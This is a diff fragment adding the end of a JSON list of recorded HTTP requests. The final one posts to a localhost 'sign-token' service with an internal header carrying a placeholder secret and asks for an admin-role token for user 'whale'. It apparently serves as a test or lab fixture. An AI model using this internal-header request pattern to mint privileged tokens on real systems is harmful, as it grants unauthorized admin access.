+        "body": "{\"username\":\"reader\",\"role\":\"member\"}"
+      }
+    },
+    {
+      "url": "http://127.0.0.1:9100/sign-token",
+      "opts": {
+        "method": "POST",
+        "headers": {
+          "content-type": "application/json",
+          "x-whcms-internal": "dummysecret"
+        },
+        "body": "{\"username\":\"whale\",\"role\":\"admin\"}"
+      }
+    }
+  ]
+}
